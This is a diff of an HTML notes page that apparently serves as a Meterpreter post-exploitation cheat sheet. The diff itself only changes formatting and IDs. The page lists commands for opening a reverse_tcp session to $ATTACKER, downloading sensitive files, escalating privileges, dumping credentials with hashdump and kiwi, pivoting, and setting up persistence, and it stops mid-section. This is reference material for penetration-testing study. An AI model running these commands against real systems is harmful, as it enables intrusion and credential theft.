@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:46 -->
+<!-- 2026-12-01 Tue 21:30 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Meterpreter</title>
@@ -868,22 +868,22 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org44d6b98">Opening a Session</a></li>
-<li><a href="#org7907d3e">Core Commands</a>
+<li><a href="#orgc7d4236">Opening a Session</a></li>
+<li><a href="#org805f7cd">Core Commands</a>
 <ul>
-<li><a href="#org880708a">System Information</a></li>
-<li><a href="#orgf7549b9">Navigation and File System</a></li>
-<li><a href="#org16c9ff9">Process Migration</a></li>
-<li><a href="#org07a18e5">Privilege Escalation</a></li>
-<li><a href="#orgf6be6d3">Credentials</a></li>
-<li><a href="#org2a477cf">Network</a></li>
-<li><a href="#orge5f08db">Session Management</a></li>
-<li><a href="#org6b65d1d">Persistence</a></li>
-<li><a href="#orgd222b1c">Covering Tracks</a></li>
+<li><a href="#org03bd650">System Information</a></li>
+<li><a href="#org1f13438">Navigation and File System</a></li>
+<li><a href="#orgeb5274c">Process Migration</a></li>
+<li><a href="#orgb0f145b">Privilege Escalation</a></li>
+<li><a href="#orgf434a94">Credentials</a></li>
+<li><a href="#orgc060765">Network</a></li>
+<li><a href="#orgbc95938">Session Management</a></li>
+<li><a href="#orgcc750ee">Persistence</a></li>
+<li><a href="#org06166e7">Covering Tracks</a></li>
 </ul>
 </li>
-<li><a href="#org4575175">Post-Exploitation Modules</a></li>
-<li><a href="#orgc443a02">Tips</a></li>
+<li><a href="#org30245b2">Post-Exploitation Modules</a></li>
+<li><a href="#orgc5c5e5d">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -902,9 +902,9 @@ Related: <a href="20260213T110116--metasploit__cybersecurity_tool.html">Metasplo
          <a href="20260314T005758--windows-privilege-escalation__concept_cybersecurity.html">Windows Privilege Escalation</a>
          <a href="20260314T005740--pivoting__concept_cybersecurity.html">Pivoting</a>
 </p>
-<div id="outline-container-org44d6b98" class="outline-2">
-<h2 id="org44d6b98">Opening a Session</h2>
-<div class="outline-text-2" id="text-org44d6b98">
+<div id="outline-container-orgc7d4236" class="outline-2">
+<h2 id="orgc7d4236">Opening a Session</h2>
+<div class="outline-text-2" id="text-orgc7d4236">
 <p>
 Generate a Meterpreter payload with <a href="20260314T005736--msfvenom__cybersecurity_tool.html">Msfvenom</a>, set up a handler
 in <a href="20260213T110116--metasploit__cybersecurity_tool.html">Metasploit</a>, deliver the payload to the target. Once it
@@ -912,15 +912,15 @@ executes, a Meterpreter session opens.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_22c1dee688814ef1bc7443ed53c1e943>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_41ac3b3c402d463dba2b52f6bbfa7700>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_22c1dee688814ef1bc7443ed53c1e943=document.querySelector('button[name=btn_22c1dee688814ef1bc7443ed53c1e943]');
-copyBtnbtn_22c1dee688814ef1bc7443ed53c1e943.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`msf6 > use exploit/multi/handler\nmsf6 > set PAYLOAD windows/x64/meterpreter/reverse_tcp\nmsf6 > set LHOST $ATTACKER\nmsf6 > set LPORT 4444\nmsf6 > run -j\n\n[*] Meterpreter session 1 opened\nmsf6 > sessions -i 1\nmeterpreter >\n`);copyBtnbtn_22c1dee688814ef1bc7443ed53c1e943.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_22c1dee688814ef1bc7443ed53c1e943.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_41ac3b3c402d463dba2b52f6bbfa7700=document.querySelector('button[name=btn_41ac3b3c402d463dba2b52f6bbfa7700]');
+copyBtnbtn_41ac3b3c402d463dba2b52f6bbfa7700.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`msf6 > use exploit/multi/handler\nmsf6 > set PAYLOAD windows/x64/meterpreter/reverse_tcp\nmsf6 > set LHOST $ATTACKER\nmsf6 > set LPORT 4444\nmsf6 > run -j\n\n[*] Meterpreter session 1 opened\nmsf6 > sessions -i 1\nmeterpreter >\n`);copyBtnbtn_41ac3b3c402d463dba2b52f6bbfa7700.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_41ac3b3c402d463dba2b52f6bbfa7700.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">msf6 &gt; use exploit/multi/handler
+<pre class="src src-shell"><code>msf6 &gt; use exploit/multi/handler
 msf6 &gt; set PAYLOAD windows/x64/meterpreter/reverse_tcp
 msf6 &gt; set LHOST $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span>
 msf6 &gt; set LPORT 4444
@@ -929,47 +929,47 @@ msf6 &gt; run -j
 [*] Meterpreter session 1 opened
 msf6 &gt; sessions -i 1
 meterpreter &gt;
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org7907d3e" class="outline-2">
-<h2 id="org7907d3e">Core Commands</h2>
-<div class="outline-text-2" id="text-org7907d3e">
+<div id="outline-container-org805f7cd" class="outline-2">
+<h2 id="org805f7cd">Core Commands</h2>
+<div class="outline-text-2" id="text-org805f7cd">
 </div>
-<div id="outline-container-org880708a" class="outline-3">
-<h3 id="org880708a">System Information</h3>
-<div class="outline-text-3" id="text-org880708a">
+<div id="outline-container-org03bd650" class="outline-3">
+<h3 id="org03bd650">System Information</h3>
+<div class="outline-text-3" id="text-org03bd650">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a63bfb0318784793bbbc0f6e1246ab50>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a0f51b29b9df4fed94930d46efa31e89>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a63bfb0318784793bbbc0f6e1246ab50=document.querySelector('button[name=btn_a63bfb0318784793bbbc0f6e1246ab50]');
-copyBtnbtn_a63bfb0318784793bbbc0f6e1246ab50.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`sysinfo        # OS, hostname, architecture, domain\ngetuid         # current user context\ngetpid         # current process ID\nps             # list all running processes\n`);copyBtnbtn_a63bfb0318784793bbbc0f6e1246ab50.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a63bfb0318784793bbbc0f6e1246ab50.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a0f51b29b9df4fed94930d46efa31e89=document.querySelector('button[name=btn_a0f51b29b9df4fed94930d46efa31e89]');
+copyBtnbtn_a0f51b29b9df4fed94930d46efa31e89.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`sysinfo        # OS, hostname, architecture, domain\ngetuid         # current user context\ngetpid         # current process ID\nps             # list all running processes\n`);copyBtnbtn_a0f51b29b9df4fed94930d46efa31e89.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a0f51b29b9df4fed94930d46efa31e89.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">sysinfo        <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">OS, hostname, architecture, domain
+<pre class="src src-shell"><code>sysinfo        <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">OS, hostname, architecture, domain
 </span>getuid         <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">current user context
 </span>getpid         <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">current process ID
 </span>ps             <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">list all running processes</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf7549b9" class="outline-3">
-<h3 id="orgf7549b9">Navigation and File System</h3>
-<div class="outline-text-3" id="text-orgf7549b9">
+<div id="outline-container-org1f13438" class="outline-3">
+<h3 id="org1f13438">Navigation and File System</h3>
+<div class="outline-text-3" id="text-org1f13438">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_09d57318191f487b91e52657bd46df87>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8f72d743b0a244fd9c040814d6f52b00>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_09d57318191f487b91e52657bd46df87=document.querySelector('button[name=btn_09d57318191f487b91e52657bd46df87]');
-copyBtnbtn_09d57318191f487b91e52657bd46df87.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`pwd            # current directory\nls             # list directory\ncd C:\\Users    # change directory\ncat file.txt   # read file\nedit file.txt  # open file editor\n\nupload /local/file.exe C:\\Temp\\file.exe\ndownload C:\\sensitive.txt /loot/sensitive.txt\n\nsearch -f *.config        # search for files by pattern\nsearch -f passwords.txt -d C:\\Users\n`);copyBtnbtn_09d57318191f487b91e52657bd46df87.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_09d57318191f487b91e52657bd46df87.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_8f72d743b0a244fd9c040814d6f52b00=document.querySelector('button[name=btn_8f72d743b0a244fd9c040814d6f52b00]');
+copyBtnbtn_8f72d743b0a244fd9c040814d6f52b00.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`pwd            # current directory\nls             # list directory\ncd C:\\Users    # change directory\ncat file.txt   # read file\nedit file.txt  # open file editor\n\nupload /local/file.exe C:\\Temp\\file.exe\ndownload C:\\sensitive.txt /loot/sensitive.txt\n\nsearch -f *.config        # search for files by pattern\nsearch -f passwords.txt -d C:\\Users\n`);copyBtnbtn_8f72d743b0a244fd9c040814d6f52b00.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8f72d743b0a244fd9c040814d6f52b00.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">pwd</span>            <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">current directory
+<pre class="src src-shell"><code><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">pwd</span>            <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">current directory
 </span>ls             <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">list directory
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">cd</span> C:\Users    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">change directory
 </span>cat file.txt   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">read file
@@ -980,13 +980,13 @@ download C:\sensitive.txt /loot/sensitive.txt
 
 search -f *.config        <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">search for files by pattern
 </span>search -f passwords.txt -d C:\Users
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org16c9ff9" class="outline-3">
-<h3 id="org16c9ff9">Process Migration</h3>
-<div class="outline-text-3" id="text-org16c9ff9">
+<div id="outline-container-orgeb5274c" class="outline-3">
+<h3 id="orgeb5274c">Process Migration</h3>
+<div class="outline-text-3" id="text-orgeb5274c">
 <p>
 Migrate into a more stable process to survive if the initial
 exploited process is killed. Also useful for inheriting
@@ -994,157 +994,157 @@ another process's token (e.g. migrate to a SYSTEM process):
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_acd1b238692949c695f33603fb2bfb78>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_03c2e01ce44046f3b38fc725ec508960>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_acd1b238692949c695f33603fb2bfb78=document.querySelector('button[name=btn_acd1b238692949c695f33603fb2bfb78]');
-copyBtnbtn_acd1b238692949c695f33603fb2bfb78.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`ps                        # find a suitable target PID\nmigrate 1234              # migrate to PID 1234\nmigrate -N explorer.exe   # migrate by process name\n`);copyBtnbtn_acd1b238692949c695f33603fb2bfb78.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_acd1b238692949c695f33603fb2bfb78.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_03c2e01ce44046f3b38fc725ec508960=document.querySelector('button[name=btn_03c2e01ce44046f3b38fc725ec508960]');
+copyBtnbtn_03c2e01ce44046f3b38fc725ec508960.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`ps                        # find a suitable target PID\nmigrate 1234              # migrate to PID 1234\nmigrate -N explorer.exe   # migrate by process name\n`);copyBtnbtn_03c2e01ce44046f3b38fc725ec508960.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_03c2e01ce44046f3b38fc725ec508960.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">ps                        <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">find a suitable target PID
+<pre class="src src-shell"><code>ps                        <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">find a suitable target PID
 </span>migrate 1234              <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">migrate to PID 1234
 </span>migrate -N explorer.exe   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">migrate by process name</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org07a18e5" class="outline-3">
-<h3 id="org07a18e5">Privilege Escalation</h3>
-<div class="outline-text-3" id="text-org07a18e5">
+<div id="outline-container-orgb0f145b" class="outline-3">
+<h3 id="orgb0f145b">Privilege Escalation</h3>
+<div class="outline-text-3" id="text-orgb0f145b">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_dfcc3a167d654755a3a51ae4cc75877b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_98eb1798711d44d091fc6751b08c0d67>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_dfcc3a167d654755a3a51ae4cc75877b=document.querySelector('button[name=btn_dfcc3a167d654755a3a51ae4cc75877b]');
-copyBtnbtn_dfcc3a167d654755a3a51ae4cc75877b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`getuid                    # confirm current privileges\ngetsystem                 # attempt automated local privesc\n                          # (named pipe impersonation etc.)\nuse post/multi/recon/local_exploit_suggester\nrun                       # suggest local privesc exploits\n`);copyBtnbtn_dfcc3a167d654755a3a51ae4cc75877b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_dfcc3a167d654755a3a51ae4cc75877b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_98eb1798711d44d091fc6751b08c0d67=document.querySelector('button[name=btn_98eb1798711d44d091fc6751b08c0d67]');
+copyBtnbtn_98eb1798711d44d091fc6751b08c0d67.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`getuid                    # confirm current privileges\ngetsystem                 # attempt automated local privesc\n                          # (named pipe impersonation etc.)\nuse post/multi/recon/local_exploit_suggester\nrun                       # suggest local privesc exploits\n`);copyBtnbtn_98eb1798711d44d091fc6751b08c0d67.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_98eb1798711d44d091fc6751b08c0d67.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">getuid                    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">confirm current privileges
+<pre class="src src-shell"><code>getuid                    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">confirm current privileges
 </span>getsystem                 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">attempt automated local privesc
 </span>                          <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">(named pipe impersonation etc.)
 </span>use post/multi/recon/local_exploit_suggester
 run                       <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">suggest local privesc exploits</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf6be6d3" class="outline-3">
-<h3 id="orgf6be6d3">Credentials</h3>
-<div class="outline-text-3" id="text-orgf6be6d3">
+<div id="outline-container-orgf434a94" class="outline-3">
+<h3 id="orgf434a94">Credentials</h3>
+<div class="outline-text-3" id="text-orgf434a94">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_723db4c8c0c44ee9937e52a29dcd13a4>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c305f27863a143dbb35662ab7db7a449>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_723db4c8c0c44ee9937e52a29dcd13a4=document.querySelector('button[name=btn_723db4c8c0c44ee9937e52a29dcd13a4]');
-copyBtnbtn_723db4c8c0c44ee9937e52a29dcd13a4.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`hashdump                  # dump local SAM hashes (requires SYSTEM)\nload kiwi                 # load Mimikatz extension (v4+ replaces mimikatz)\ncreds_all                 # dump all credentials (kiwi)\nlsa_dump_sam              # dump SAM via LSA (kiwi)\nlsa_dump_secrets          # dump LSA secrets (kiwi)\n`);copyBtnbtn_723db4c8c0c44ee9937e52a29dcd13a4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_723db4c8c0c44ee9937e52a29dcd13a4.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c305f27863a143dbb35662ab7db7a449=document.querySelector('button[name=btn_c305f27863a143dbb35662ab7db7a449]');
+copyBtnbtn_c305f27863a143dbb35662ab7db7a449.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`hashdump                  # dump local SAM hashes (requires SYSTEM)\nload kiwi                 # load Mimikatz extension (v4+ replaces mimikatz)\ncreds_all                 # dump all credentials (kiwi)\nlsa_dump_sam              # dump SAM via LSA (kiwi)\nlsa_dump_secrets          # dump LSA secrets (kiwi)\n`);copyBtnbtn_c305f27863a143dbb35662ab7db7a449.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c305f27863a143dbb35662ab7db7a449.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">hashdump                  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">dump local SAM hashes (requires SYSTEM)
+<pre class="src src-shell"><code>hashdump                  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">dump local SAM hashes (requires SYSTEM)
 </span>load kiwi                 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">load Mimikatz extension (v4+ replaces mimikatz)
 </span>creds_all                 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">dump all credentials (kiwi)
 </span>lsa_dump_sam              <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">dump SAM via LSA (kiwi)
 </span>lsa_dump_secrets          <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">dump LSA secrets (kiwi)</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org2a477cf" class="outline-3">
-<h3 id="org2a477cf">Network</h3>
-<div class="outline-text-3" id="text-org2a477cf">
+<div id="outline-container-orgc060765" class="outline-3">
+<h3 id="orgc060765">Network</h3>
+<div class="outline-text-3" id="text-orgc060765">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_41174e3cf87a4c419e3da7630acadb38>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2fd75b691d0743ef968465587b1ee018>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_41174e3cf87a4c419e3da7630acadb38=document.querySelector('button[name=btn_41174e3cf87a4c419e3da7630acadb38]');
-copyBtnbtn_41174e3cf87a4c419e3da7630acadb38.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`ipconfig                  # network interfaces\narp                       # ARP table\nnetstat                   # active connections\nportfwd add -l 3389 -p 3389 -r 192.168.1.10   # port forward\nroute add 192.168.2.0/24 1                      # add pivot route via session 1\n`);copyBtnbtn_41174e3cf87a4c419e3da7630acadb38.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_41174e3cf87a4c419e3da7630acadb38.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_2fd75b691d0743ef968465587b1ee018=document.querySelector('button[name=btn_2fd75b691d0743ef968465587b1ee018]');
+copyBtnbtn_2fd75b691d0743ef968465587b1ee018.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`ipconfig                  # network interfaces\narp                       # ARP table\nnetstat                   # active connections\nportfwd add -l 3389 -p 3389 -r 192.168.1.10   # port forward\nroute add 192.168.2.0/24 1                      # add pivot route via session 1\n`);copyBtnbtn_2fd75b691d0743ef968465587b1ee018.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2fd75b691d0743ef968465587b1ee018.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">ipconfig                  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">network interfaces
+<pre class="src src-shell"><code>ipconfig                  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">network interfaces
 </span>arp                       <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">ARP table
 </span>netstat                   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">active connections
 </span>portfwd add -l 3389 -p 3389 -r 192.168.1.10   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">port forward
 </span>route add 192.168.2.0/24 1                      <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">add pivot route via session 1</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orge5f08db" class="outline-3">
-<h3 id="orge5f08db">Session Management</h3>
-<div class="outline-text-3" id="text-orge5f08db">
+<div id="outline-container-orgbc95938" class="outline-3">
+<h3 id="orgbc95938">Session Management</h3>
+<div class="outline-text-3" id="text-orgbc95938">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8dc8c1e0ecd64311b3f940eb07a9fc61>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_3fe59be16cb7434fb3256d39d853527c>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8dc8c1e0ecd64311b3f940eb07a9fc61=document.querySelector('button[name=btn_8dc8c1e0ecd64311b3f940eb07a9fc61]');
-copyBtnbtn_8dc8c1e0ecd64311b3f940eb07a9fc61.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`background      # background session, return to msfconsole (Ctrl+Z)\nsessions -l     # list sessions\nsessions -i 1   # re-enter session\n`);copyBtnbtn_8dc8c1e0ecd64311b3f940eb07a9fc61.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8dc8c1e0ecd64311b3f940eb07a9fc61.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_3fe59be16cb7434fb3256d39d853527c=document.querySelector('button[name=btn_3fe59be16cb7434fb3256d39d853527c]');
+copyBtnbtn_3fe59be16cb7434fb3256d39d853527c.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`background      # background session, return to msfconsole (Ctrl+Z)\nsessions -l     # list sessions\nsessions -i 1   # re-enter session\n`);copyBtnbtn_3fe59be16cb7434fb3256d39d853527c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3fe59be16cb7434fb3256d39d853527c.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">background      <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">background session, return to msfconsole (Ctrl+Z)
+<pre class="src src-shell"><code>background      <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">background session, return to msfconsole (Ctrl+Z)
 </span>sessions -l     <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">list sessions
 </span>sessions -i 1   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">re-enter session</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org6b65d1d" class="outline-3">
-<h3 id="org6b65d1d">Persistence</h3>
-<div class="outline-text-3" id="text-org6b65d1d">
+<div id="outline-container-orgcc750ee" class="outline-3">
+<h3 id="orgcc750ee">Persistence</h3>
+<div class="outline-text-3" id="text-orgcc750ee">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6928225010d54327ba6768a7dc8b8e55>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ebd2cb458d9a4047b20266c1d8677e75>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6928225010d54327ba6768a7dc8b8e55=document.querySelector('button[name=btn_6928225010d54327ba6768a7dc8b8e55]');
-copyBtnbtn_6928225010d54327ba6768a7dc8b8e55.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`run post/windows/manage/persistence_exe STARTUP=SCHEDULER\nrun post/linux/manage/cron_persistence\n`);copyBtnbtn_6928225010d54327ba6768a7dc8b8e55.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6928225010d54327ba6768a7dc8b8e55.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ebd2cb458d9a4047b20266c1d8677e75=document.querySelector('button[name=btn_ebd2cb458d9a4047b20266c1d8677e75]');
+copyBtnbtn_ebd2cb458d9a4047b20266c1d8677e75.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`run post/windows/manage/persistence_exe STARTUP=SCHEDULER\nrun post/linux/manage/cron_persistence\n`);copyBtnbtn_ebd2cb458d9a4047b20266c1d8677e75.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ebd2cb458d9a4047b20266c1d8677e75.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">run post/windows/manage/persistence_exe <span style="color: var(--clr-variable); background-color: var(--bg-variable);">STARTUP</span>=SCHEDULER
